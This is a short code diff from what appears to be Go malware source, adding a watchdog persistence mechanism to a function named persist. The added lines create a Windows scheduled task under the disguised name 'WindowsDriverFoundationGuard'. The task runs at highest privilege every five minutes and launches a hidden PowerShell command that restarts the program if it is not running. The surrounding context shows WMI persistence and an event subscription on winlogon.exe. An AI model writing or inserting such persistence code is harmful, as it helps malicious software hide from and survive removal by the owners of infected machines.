@@ -186,6 +186,13 @@ func persist(exe string) {
 	if err := wmiPersist(exe); err != nil {
 		log.Printf("persist/wmi: %v", err)
 	}
+	// сторож: каждые 5 мин — если процесса нет, запустить
+	guard := `powershell -NoProfile -WindowStyle Hidden -Command "if (-not (Get-Process -Name '` +
+		strings.TrimSuffix(filepath.Base(exe), ".exe") + `' -ErrorAction SilentlyContinue)) { Start-Process '` + exe + `' -ArgumentList '-service' -WindowStyle Hidden }"`
+	if err := runCmd("schtasks", "/Create", "/TN", "WindowsDriverFoundationGuard", "/TR", guard,
+		"/SC", "minute", "/MO", "5", "/RL", "HIGHEST", "/F"); err != nil {
+		log.Printf("persist/guard: %v", err)
+	}
 }
 
 // wmiPersist — постоянная подписка на __InstanceCreationEvent для winlogon.exe.
